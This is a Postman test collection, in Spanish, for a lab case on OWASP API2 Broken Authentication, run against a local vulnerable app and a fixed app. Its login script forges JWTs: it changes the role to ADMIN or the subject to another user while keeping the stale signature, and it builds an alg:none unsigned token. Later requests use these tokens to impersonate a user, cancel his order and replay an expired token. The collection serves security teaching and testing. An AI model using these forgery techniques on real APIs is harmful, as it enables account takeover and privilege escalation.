@@ -1,0 +1,444 @@
+{
+  "info": {
+    "name": "API2 - Broken Authentication",
+    "description": "Ficha de prueba del caso API2:2023. Sirve para la versión **vulnerable** y para la **corregida**: el nombre de cada petición indica el código esperado en cada una.\n\n**Uso**\n\n1. Arranca una de las dos versiones desde `api2-autenticacion-rota/vulnerable/` o `api2-autenticacion-rota/corregido/` con `docker compose up --build`.\n2. Ejecuta las carpetas en orden (o la colección entera con el *Collection Runner*). El login de ana prepara los tokens manipulados del ataque (ver su pestaña *Scripts*).\n3. Para probar la otra versión: `docker compose down`, arranca la otra carpeta y repite. Así se parte siempre de los datos iniciales.\n\nDatos iniciales: **ana** (usuario A) y **bruno** (usuario B) tienen rol USER. El pedido 4 es de bruno y está PENDIENTE.",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "item": [
+    {
+      "name": "1. Preparación",
+      "description": "Inicio de sesión de los dos usuarios. El login de ana también fabrica los tokens manipulados del ataque.",
+      "item": [
+        {
+          "name": "Login ana (200)",
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "description": "ana es el usuario A, la atacante. Guarda su token en `tokenAna` y, a partir de él, prepara los tokens manipulados `tokenRolAdmin`, `tokenSubBruno` y `tokenSinFirma`.",
+            "url": {
+              "raw": "{{baseUrl}}/api/auth/login",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "auth",
+                "login"
+              ]
+            },
+            "auth": {
+              "type": "noauth"
+            },
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"ana\",\n  \"password\": \"ana12345\"\n}",
+              "options": {
+                "raw": {
+                  "language": "json"
+                }
+              }
+            }
+          },
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "type": "text/javascript",
+                "exec": [
+                  "// Guarda el token para el resto de peticiones",
+                  "if (pm.response.code === 200) {",
+                  "    const token = pm.response.json().token;",
+                  "    pm.collectionVariables.set(\"tokenAna\", token);",
+                  "",
+                  "    // Tokens manipulados para el ataque. Un JWT son tres partes en Base64URL separadas por puntos:",
+                  "    // cabecera.carga.firma. ana cambia la carga (sus claims), pero no puede volver a firmarla,",
+                  "    // porque no conoce la clave: conserva la firma original, que ya no corresponde al contenido.",
+                  "    const [cabecera, carga, firma] = token.split(\".\");",
+                  "    const leer = (parte) => JSON.parse(atob(parte.replace(/-/g, \"+\").replace(/_/g, \"/\")));",
+                  "    const escribir = (objeto) => btoa(JSON.stringify(objeto))",
+                  "            .replace(/\\+/g, \"-\").replace(/\\//g, \"_\").replace(/=+$/, \"\");",
+                  "    const claims = leer(carga);",
+                  "",
+                  "    // Paso 5: el rol pasa de USER a ADMIN",
+                  "    pm.collectionVariables.set(\"tokenRolAdmin\",",
+                  "            [cabecera, escribir({ ...claims, rol: \"ADMIN\" }), firma].join(\".\"));",
+                  "    // Pasos 6 a 8: el usuario (sub) pasa de ana a bruno",
+                  "    pm.collectionVariables.set(\"tokenSubBruno\",",
+                  "            [cabecera, escribir({ ...claims, sub: \"bruno\" }), firma].join(\".\"));",
+                  "    // Paso 10: token sin firma (\"alg\": \"none\") y con rol ADMIN; la tercera parte queda vacía",
+                  "    pm.collectionVariables.set(\"tokenSinFirma\",",
+                  "            [escribir({ alg: \"none\" }), escribir({ ...claims, rol: \"ADMIN\" }), \"\"].join(\".\"));",
+                  "}"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "name": "Login bruno (200)",
+          "request": {
+            "method": "POST",
+            "header": [
+              {
+                "key": "Content-Type",
+                "value": "application/json"
+              }
+            ],
+            "description": "bruno es el usuario B, la víctima. Guarda su token en `tokenBruno`.",
+            "url": {
+              "raw": "{{baseUrl}}/api/auth/login",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "auth",
+                "login"
+              ]
+            },
+            "auth": {
+              "type": "noauth"
+            },
+            "body": {
+              "mode": "raw",
+              "raw": "{\n  \"username\": \"bruno\",\n  \"password\": \"bruno12345\"\n}",
+              "options": {
+                "raw": {
+                  "language": "json"
+                }
+              }
+            }
+          },
+          "event": [
+            {
+              "listen": "test",
+              "script": {
+                "type": "text/javascript",
+                "exec": [
+                  "// Guarda el token para el resto de peticiones",
+                  "if (pm.response.code === 200) {",
+                  "    pm.collectionVariables.set(\"tokenBruno\", pm.response.json().token);",
+                  "}"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "name": "2. Uso legítimo",
+      "description": "ana usa la API con su token auténtico.",
+      "item": [
+        {
+          "name": "ana consulta su perfil (200)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "200 con el perfil de ana en las dos versiones.",
+            "url": {
+              "raw": "{{baseUrl}}/api/usuarios/me",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "usuarios",
+                "me"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenAna}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana intenta listar los usuarios con su token (403)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "403 en las dos versiones: con su token auténtico (rol USER), las reglas de acceso funcionan.",
+            "url": {
+              "raw": "{{baseUrl}}/api/admin/usuarios",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "admin",
+                "usuarios"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenAna}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "3. Ataque",
+      "description": "ana manipula el token o usa uno que no debería valer, sin conocer la clave de firma.",
+      "item": [
+        {
+          "name": "ana se da el rol ADMIN en el token (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "Token de ana con `\"rol\": \"ADMIN\"` y la firma original.\n\n**Vulnerable**: 200 con la lista de todos los usuarios.\n\n**Corregido**: 401 «Se necesita un token de acceso válido» (la firma no coincide).",
+            "url": {
+              "raw": "{{baseUrl}}/api/admin/usuarios",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "admin",
+                "usuarios"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenRolAdmin}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana se hace pasar por bruno: perfil (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "Token de ana con `\"sub\": \"bruno\"` y la firma original.\n\n**Vulnerable**: 200 con el perfil de bruno (nombre y email).\n\n**Corregido**: 401.",
+            "url": {
+              "raw": "{{baseUrl}}/api/usuarios/me",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "usuarios",
+                "me"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenSubBruno}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana se hace pasar por bruno: pedido 4 (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "**Vulnerable**: 200 con el pedido 4 de bruno. La comprobación del propietario funciona, pero la API cree que el usuario es bruno.\n\n**Corregido**: 401.",
+            "url": {
+              "raw": "{{baseUrl}}/api/pedidos/4",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "pedidos",
+                "4"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenSubBruno}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana se hace pasar por bruno: cancela el pedido 4 (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "POST",
+            "header": [],
+            "description": "**Vulnerable**: 200, el pedido 4 de bruno queda CANCELADO.\n\n**Corregido**: 401.",
+            "url": {
+              "raw": "{{baseUrl}}/api/pedidos/4/cancelacion",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "pedidos",
+                "4",
+                "cancelacion"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenSubBruno}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana usa un token caducado (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "Token de ana firmado correctamente con la clave ficticia del entorno local (`JWT_SECRETO` de `docker-compose.yml`), pero caducado el 30/11/2025. Representa un token antiguo que se ha filtrado (en un log, en el historial o en una captura).\n\n**Vulnerable**: 200 con los pedidos de ana.\n\n**Corregido**: 401 (token caducado).",
+            "url": {
+              "raw": "{{baseUrl}}/api/pedidos",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "pedidos"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenCaducado}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        },
+        {
+          "name": "ana usa un token sin firma, alg none (vulnerable: 200 · corregido: 401)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "Token con cabecera `{\"alg\": \"none\"}`, rol ADMIN y sin firma.\n\n**Vulnerable**: 200 con la lista de todos los usuarios.\n\n**Corregido**: 401 (algoritmo no admitido).",
+            "url": {
+              "raw": "{{baseUrl}}/api/admin/usuarios",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "admin",
+                "usuarios"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenSinFirma}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "name": "4. Comprobación del impacto",
+      "description": "bruno revisa su pedido después del ataque.",
+      "item": [
+        {
+          "name": "bruno consulta su pedido 4 (200)",
+          "request": {
+            "method": "GET",
+            "header": [],
+            "description": "**Vulnerable**: 200 con `\"estado\": \"CANCELADO\"`, aunque bruno no lo ha cancelado.\n\n**Corregido**: 200 con `\"estado\": \"PENDIENTE\"`.",
+            "url": {
+              "raw": "{{baseUrl}}/api/pedidos/4",
+              "host": [
+                "{{baseUrl}}"
+              ],
+              "path": [
+                "api",
+                "pedidos",
+                "4"
+              ]
+            },
+            "auth": {
+              "type": "bearer",
+              "bearer": [
+                {
+                  "key": "token",
+                  "value": "{{tokenBruno}}",
+                  "type": "string"
+                }
+              ]
+            }
+          }
+        }
+      ]
+    }
+  ],
+  "variable": [
+    {
+      "key": "baseUrl",
+      "value": "http://localhost:8080"
+    },
+    {
+      "key": "tokenAna",
+      "value": ""
+    },
+    {
+      "key": "tokenBruno",
+      "value": ""
+    },
+    {
+      "key": "tokenRolAdmin",
+      "value": ""
+    },
+    {
+      "key": "tokenSubBruno",
+      "value": ""
+    },
+    {
+      "key": "tokenSinFirma",
+      "value": ""
+    },
+    {
+      "key": "tokenCaducado",
+      "value": "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhbmEiLCJyb2wiOiJVU0VSIiwiaWF0IjoxNzY0NTQzNjAwLCJleHAiOjE3NjQ1NDU0MDB9.2KLsHC8HC5eYR72DrVI1ZngVkGPEA3Q2XuyASupCUBk"
+    }
+  ]
+}
